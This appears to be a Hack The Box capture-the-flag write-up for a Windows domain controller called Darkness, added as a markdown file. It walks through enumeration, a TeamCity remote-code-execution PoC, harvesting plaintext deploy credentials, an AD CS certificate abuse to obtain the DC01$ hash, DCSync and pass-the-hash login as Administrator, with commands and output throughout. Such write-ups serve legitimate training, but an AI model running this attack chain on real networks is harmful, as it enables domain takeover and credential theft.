@@ -1,0 +1,221 @@
+---
+title: Darkness
+date: '2026-12-14'
+description: 'Hack The Box Darkness (warmup maybe)'
+type: writeup
+platform: hackthebox
+cover: /mdx_images/dutybound/cover.png
+tags:
+  - HTB
+  - WINDOWS
+  - ACTIVE-MACHINE
+---
+
+# بِسْمِ اللَّهِ الرَّحْمَنِ الرَّحِيمِ
+
+In this writeup, we are going through **Darkness** from Hack The Box. The target is
+`DARKNESS`, a Windows domain controller. I started by checking what it exposed before looking for a way in.
+
+## Enumeration
+
+I ran a full port scan, then checked the services on the interesting ports:
+
+```bash
+ζ nmap -sCV 10.129.XX.XXX
+
+PORT     STATE SERVICE       VERSION
+53/tcp   open  domain        Simple DNS Plus
+80/tcp   open  http          Microsoft IIS httpd 10.0
+|_http-server-header: Microsoft-IIS/10.0
+|_http-title: Did not follow redirect to http://darkness.htb/
+88/tcp   open  kerberos-sec  Microsoft Windows Kerberos (server time: 2026-12-xX 0X:XX:48Z)
+135/tcp  open  msrpc         Microsoft Windows RPC
+139/tcp  open  netbios-ssn   Microsoft Windows netbios-ssn
+389/tcp  open  ldap          Microsoft Windows Active Directory LDAP (Domain: DARKNESS.HTB, Site: Default-First-Site-Name)
+|_ssl-date: TLS randomness does not represent time
+| ssl-cert: Subject: 
+| Subject Alternative Name: DNS:DC01.DARKNESS.HTB, DNS:DARKNESS.HTB, DNS:DARKNESS
+| Not valid before: 2026-11-26T02:45:45
+|_Not valid after:  2106-11-26T02:45:45
+445/tcp  open  microsoft-ds?
+464/tcp  open  kpasswd5?
+593/tcp  open  ncacn_http    Microsoft Windows RPC over HTTP 1.0
+636/tcp  open  ssl/ldap      Microsoft Windows Active Directory LDAP (Domain: DARKNESS.HTB, Site: Default-First-Site-Name)
+|_ssl-date: TLS randomness does not represent time
+| ssl-cert: Subject: 
+| Subject Alternative Name: DNS:DC01.DARKNESS.HTB, DNS:DARKNESS.HTB, DNS:DARKNESS
+| Not valid before: 2026-11-26T02:45:45
+|_Not valid after:  2106-11-26T02:45:45
+3268/tcp open  ldap          Microsoft Windows Active Directory LDAP (Domain: DARKNESS.HTB, Site: Default-First-Site-Name)
+| ssl-cert: Subject: 
+| Subject Alternative Name: DNS:DC01.DARKNESS.HTB, DNS:DARKNESS.HTB, DNS:DARKNESS
+| Not valid before: 2026-11-26T02:45:45
+|_Not valid after:  2106-11-26T02:45:45
+|_ssl-date: TLS randomness does not represent time
+3269/tcp open  ssl/ldap      Microsoft Windows Active Directory LDAP (Domain: DARKNESS.HTB, Site: Default-First-Site-Name)
+| ssl-cert: Subject: 
+| Subject Alternative Name: DNS:DC01.DARKNESS.HTB, DNS:DARKNESS.HTB, DNS:DARKNESS
+| Not valid before: 2026-11-26T02:45:45
+|_Not valid after:  2106-11-26T02:45:45
+|_ssl-date: TLS randomness does not represent time
+5985/tcp open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-server-header: Microsoft-HTTPAPI/2.0
+|_http-title: Not Found
+Service Info: Host: DC01; OS: Windows; CPE: cpe:/o:microsoft:windows
+
+
+```
+
+`http://darkness.htb` showed a static company page  nothing worth it .
+so i tried to enumerate every services i could that has null session until a find  a subdoamin while searching ldap **`devops-portal.darkness.htb`**
+
+```
+ζ ldapsearch -x -H ldap://10.129.XX.XXX -LLL -s sub \                                                  
+  -b "DC=darkness.htb,CN=MicrosoftDNS,DC=DomainDnsZones,DC=darkness,DC=htb" \
+  "(objectClass=dnsNode)" name
+
+dn: DC=devops-portal,DC=DARKNESS.HTB,CN=MicrosoftDNS,DC=DomainDnsZones,DC=DARK
+ NESS,DC=HTB
+name: devops-portal
+
+```
+
+That vhost served **TeamCity**: version **2026.1.2 (build 222647)**
+
+## Foothold — TeamCity
+
+The version is vulnerable to **CVE-2026-63077** after looking for a POC 
+I used [this public PoC](https://raw.githubusercontent.com/AnggaTechI/CVE-2026-63077/refs/heads/main/exploit.py). Its command runner uses `bash -c`, so I changed it to `cmd /c` for this Windows target.
+
+```bash
+ζ echo 'devops-portal.darkness.htb\nwhoami\n1\n' | python3 exploit.py
+
+[+] Target: http://devops-portal.darkness.htb
+[+] Registered agent: session 18:c96000d3750bd32fbed40e9fa5e7061b
+[+] Deserialization sent: /app/agents/v1/commands/error → HTTP 500
+[+] JSP triggered: /fbce96386a12.jspws → HTTP 200
+
+-------------------------------------------------------
+darkness\svc_teamcity
+-------------------------------------------------------
+
+[+] RCE SUCCESS: whoami
+
+```
+I got an interactive shell as `svc_teamcity` and kept looking through TeamCity's files. Eventually I came across `C:\ProgramData\JetBrains\TeamCity\config\projects\PlatformEngineering\buildTypes\PlatformEngineering_Engineering.xml`. I read it to see if there was anything useful inside.
+---
+
+### Finding domain credentials
+
+so after reading the file 
+```bash
+
+[*] Target URL or file: devops-portal.darkness.htb
+[*] Command: type C:\ProgramData\JetBrains\TeamCity\config\projects\PlatformEngineering\buildTypes\PlatformEngineering_Engineering.xml
+[*] Threads (default 10):
+
+  <settings>
+    <parameters>
+      <param name="env.DEPLOY_CREDS" value="DARKNESS\l.dustiness:k7m3np9qx2vw" spec="text" />
+    </parameters>
+  </settings>
+</build-type>
+```
+we can see that we have a credentials for the user l.dustiness
+
+```text
+DARKNESS\l.dustiness : k7m3np9qx2vw
+```
+
+---
+
+## Domain foothold
+
+I checked whether `l.dustiness` could authenticate with WinRM:
+
+```bash
+ζ nxc winrm 10.129.XX.XXX -u l.dustiness -p 'k7m3np9qx2vw' -d DARKNESS.HTB
+ζ evil-winrm -i 10.129.XX.XXX -u l.dustiness -p 'k7m3np9qx2vw'
+```
+LDAP enumeration showed only six user objects (`Administrator`, `Guest`, `DC01$`, `krbtgt`,
+`svc_teamcity`, `l.dustiness`), one computer (`DC01`), and no exploitable ACLs for our user.
+
+
+---
+
+### AD CS enumeration
+
+```bash
+ζ certipy-ad find -u l.dustiness@darkness.htb -p 'k7m3np9qx2vw' -dc-ip 10.129.XX.XXX -enabled
+```
+certipy-ad output gives us that the machine template is enabled and enrooled by domain Computer so a machine account we control can request from it
+```powershell
+*Evil-WinRM* PS C:\Users\l.dustiness\Documents> certutil -getreg policy\EditFlags
+HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\CertSvc\Configuration\DARKNESS-CA\PolicyModules\CertificateAuthority_MicrosoftDefault.Policy\EditFlags:
+
+  EditFlags REG_DWORD = 11014e (1114446)
+    EDITF_REQUESTEXTENSIONLIST -- 2
+    EDITF_DISABLEEXTENSIONLIST -- 4
+    EDITF_ADDOLDKEYUSAGE -- 8
+    EDITF_BASICCONSTRAINTSCRITICAL -- 40 (64)
+    EDITF_ENABLEAKIKEYID -- 100 (256)
+    EDITF_ENABLEDEFAULTSMIME -- 10000 (65536)
+    EDITF_ENABLECHASECLIENTDC -- 100000 (1048576)
+CertUtil: -getreg command completed successfully.
+
+```
+here as we can see that EDITF_ENABLEDEFAULTSMIME -- 10000 (65536) is enabled so we combine both output and it lead us to the CVE called certighost so we may try my luck and execute it 
+
+---
+
+## Privilege escalation — AD CS
+
+---
+
+so after i verified with Claude i found out it is certighost  so by running the poc we can get the NT of dc01 
+``` bash
+python3 certighost.py -d darkness.htb -u l.dustiness -p 'k7m3np9qx2vw' --dc-ip 10.129.XX.XXX --ca DARKNESS-CA --target-san DC01$
+```
+if u are unlucky as me and it shows you an error of clock you may use faketime and 
+``` bash
+ζ sudo faketime -f "@$(date -d '+28799 seconds' '+%Y-%m-%d %H:%M:%S')" python3 certighost.py -d darkness.htb -u l.dustiness -p 'k7m3np9qx2vw' --dc-ip 10.129.XX.XXX --ca DARKNESS-CA --target-san DC01$
+[*] Connecting to LDAPS
+[*] Detecting infrastructure
+    DC: 10.129.XX.XXX | CA: DARKNESS-CA (10.129.XX.XXX)
+    Target: DC01$ | SID: S-1-5-21-1152179935-589108180-1989892463-1000
+[*] Creating computer: GHOSTEDNBIVCC$
+[*] Starting rogue servers (LSA:445 + LDAP:389)
+[*] Requesting certificate (template=Machine, cdc=10.10.XX.XXX)
+    Saved: dc01.pfx
+[*] PKINIT as DC01$
+[*] Got hash for DC01$:
+    DC01$:aad3b435b51404eeaad3b435b51404ee:cca8262586dc7ff885cb26a866a2dd6b
+    ccache: dc01.ccache
+[*] GGW
+```
+### Domain administrator and root flag
+
+With its NT hash, DCSync the domain:
+
+```bash
+impacket-secretsdump -just-dc -hashes :<DC01_NT_HASH> 'DARKNESS/DC01$'@10.129.XX.XXX
+Impacket v0.14.0.dev0+202****1209.91559.ae0c07c0 - Copyright Fortra, LLC and its affiliated companies 
+
+[*] Dumping Domain Credentials (domain\uid:rid:lmhash:nthash)
+[*] Using the DRSUAPI method to get NTDS.DIT secrets
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:55beb15d8445d7d75737d417bXXXXXX:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+krbtgt:502:aad3b435b51404eeaad3b435b51404ee........................
+```
+and easy login with evil-winrm 
+```bash
+# WinRM + execute
+nxc winrm 10.129.XX.XXX -u Administrator -H 55beb15d8445d7d75737d417bXXXXXX
+
+WINRM       10.129.XX.XXX   5985   DC01             [+] DARKNESS.HTB\Administrator:55beb15d8445d7d75737d417bXXXXXX (Pwn3d!)
+
+
+# or interactive
+evil-winrm -i 10.129.XX.XXX -u Administrator -H 55beb15d8445d7d75737d417bXXXXXX
+```
+GG
